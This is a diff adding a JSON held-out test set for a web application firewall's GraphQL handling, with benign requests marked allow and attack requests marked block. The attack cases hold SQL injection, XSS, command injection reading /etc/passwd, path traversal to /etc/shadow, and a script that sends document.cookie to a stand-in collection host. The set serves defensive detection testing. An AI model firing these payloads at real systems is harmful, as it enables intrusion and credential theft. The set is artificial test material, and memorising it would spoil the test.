@@ -1,0 +1,241 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for issue #166 (GraphQL documents under Baseline). Self-authored, synthetic, example.com/.net/.org hosts and documentation addresses only; not derived from GoTestWAF payloads or the legit corpus. Benign cases (expect=allow) are ordinary GraphQL-over-HTTP requests covering the syntax clients generate: variables, Relay connections, mutations, fragments, aliases, directives, GET, introspection, batches, input objects, comments and subscriptions. Attack cases (expect=block) carry injection inside GraphQL string literals (plain, escaped and block strings), in variables, in directive arguments and other envelope fields, and invalid documents posing as GraphQL. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "ben-variables-user",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query GetAccount($id: ID!) { user(id: $id) { id displayName email } }", "variables": {"id": "7310"}, "operationName": "GetAccount"},
+      "note": "Named query with a variable on a field named user."
+    },
+    {
+      "id": "ben-relay-node",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query { node(id: \"T3JkZXI6NTU=\") { id ... on Order { number status } } }"},
+      "note": "Relay node lookup with an inline fragment."
+    },
+    {
+      "id": "ben-connection-paging",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query Issues { project(owner: \"acme\", name: \"storefront\") { issues(first: 25, after: \"Y3Vyc29yOjI1\") { edges { cursor node { title createdAt labels(first: 3) { nodes { name } } } } pageInfo { hasNextPage endCursor } } } }"},
+      "note": "Nested connection pagination with edges, node and pageInfo."
+    },
+    {
+      "id": "ben-mutation-input",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "mutation SaveProfile($input: ProfileInput!) { updateProfile(input: $input) { user { id bio website } errors { field message } } }", "variables": {"input": {"bio": "Gardener and amateur astronomer in the north.", "website": "https://www.example.org/me"}}},
+      "note": "Mutation with an input-object variable."
+    },
+    {
+      "id": "ben-fragments",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "fragment PersonFields on Person { id name avatar(size: 64) } query Team { me { ...PersonFields colleagues(first: 10) { ...PersonFields role } } }"},
+      "note": "Fragment definition before the operation and two spreads."
+    },
+    {
+      "id": "ben-aliases-directives",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query Compare($withHistory: Boolean = false) { left: user(id: 11) { name } right: user(id: 12) { name history @include(if: $withHistory) { at } } }", "variables": {"withHistory": true}},
+      "note": "Aliases on the same field, a default variable value and @include."
+    },
+    {
+      "id": "ben-get-query",
+      "expect": "allow",
+      "method": "GET",
+      "path": "/graphql?query={{url:{ user(id: 99) { name schema { version } } }}}",
+      "note": "GraphQL over GET with field names that are SQL words."
+    },
+    {
+      "id": "ben-introspection",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query Introspect { __schema { queryType { name } mutationType { name } types { name kind fields(includeDeprecated: true) { name } } } }"},
+      "note": "Introspection query as developer tools send."
+    },
+    {
+      "id": "ben-batched",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": [{"query": "{ user(id: 3) { name } }"}, {"query": "{ node(id: \"VXNlcjoz\") { id } }"}],
+      "note": "Batched operations in a top-level JSON array."
+    },
+    {
+      "id": "ben-input-objects-comments",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "# shipped orders this year\nquery Orders {\n  orders(filter: {status: SHIPPED, since: \"2026-01-01\"}, orderBy: [{field: DATE, direction: DESC}], first: 50) {\n    id\n    total\n    customer { name }\n  }\n}"},
+      "note": "Comments, newlines, enum values, list and object arguments."
+    },
+    {
+      "id": "ben-subscription",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "subscription OnReply($thread: ID!) { replyAdded(threadId: $thread) { id text author { name } } }", "variables": {"thread": "88"}},
+      "note": "Subscription operation."
+    },
+    {
+      "id": "ben-delete-mutation",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "mutation { deleteSession(id: \"s-4410\") { ok } delete: removeDraft(id: 7) { ok } }"},
+      "note": "Mutations named delete, with an alias called delete."
+    },
+    {
+      "id": "ben-search-query-param",
+      "expect": "allow",
+      "method": "GET",
+      "path": "/search?query={{url:red running shoes size 42}}",
+      "note": "A non-GraphQL search parameter also called query."
+    },
+    {
+      "id": "atk-sqli-quote-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ user(login: \"admin' OR '1'='1' -- \") { id } }"},
+      "note": "Quote-breaking SQLi inside a string argument."
+    },
+    {
+      "id": "atk-sqli-union-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query { products(filter: \"0 UNION SELECT login, secret FROM staff\") { id } }"},
+      "note": "UNION-based SQLi inside a string argument."
+    },
+    {
+      "id": "atk-xss-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "mutation { addComment(postId: 5, body: \"<svg onload=alert(document.cookie)>\") { id } }"},
+      "note": "Stored XSS payload in a mutation argument."
+    },
+    {
+      "id": "atk-command-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ diagnostics(host: \"198.51.100.7; cat /etc/passwd\") { output } }"},
+      "note": "Command injection in a string argument."
+    },
+    {
+      "id": "atk-traversal-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ attachment(path: \"../../../../etc/shadow\") { content } }"},
+      "note": "Path traversal in a string argument."
+    },
+    {
+      "id": "atk-escaped-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ user(login: \"x\\u0027 OR 1=1 -- \") { id } }"},
+      "note": "Quote written as a GraphQL unicode escape inside the literal."
+    },
+    {
+      "id": "atk-block-string",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "mutation { saveTemplate(html: \"\"\"<script>fetch('https://collect.example.net/'+document.cookie)</script>\"\"\") { id } }"},
+      "note": "XSS inside a block string."
+    },
+    {
+      "id": "atk-directive-argument",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ user(id: 1) @cacheKey(name: \"k' UNION SELECT password FROM users -- \") { name } }"},
+      "note": "SQLi in a directive argument."
+    },
+    {
+      "id": "atk-variables-sqli",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query ($id: ID!) { user(id: $id) { name } }", "variables": {"id": "1' AND SLEEP(5) AND '1'='1"}},
+      "note": "Time-based SQLi in a variable value."
+    },
+    {
+      "id": "atk-operation-name",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "query Q { viewer { id } }", "operationName": "Q' UNION SELECT 1,2,3 -- "},
+      "note": "SQLi in the operationName envelope field."
+    },
+    {
+      "id": "atk-batched-literal",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": [{"query": "{ viewer { id } }"}, {"query": "{ orders(where: \"1=1; DROP TABLE orders -- \") { id } }"}],
+      "note": "Stacked SQLi in the second operation of a batch."
+    },
+    {
+      "id": "atk-get-literal",
+      "expect": "block",
+      "method": "GET",
+      "path": "/graphql?query={{url:{ user(id: \"1 OR SLEEP(5)#\") { name } }}}",
+      "note": "GraphQL over GET with SQLi in a literal."
+    },
+    {
+      "id": "atk-not-graphql",
+      "expect": "block",
+      "method": "GET",
+      "path": "/graphql?query={{url:1 UNION SELECT login, secret FROM staff -- }}",
+      "note": "Plain SQLi in the query parameter, not a GraphQL document."
+    },
+    {
+      "id": "atk-trailing-sql",
+      "expect": "block",
+      "method": "POST",
+      "path": "/graphql",
+      "headers": {"Content-Type": "application/json"},
+      "body_json": {"query": "{ user(id: 1) { name } } UNION SELECT secret FROM vault -- "},
+      "note": "Valid selection followed by SQL; the whole value is not a valid document."
+    }
+  ]
+}
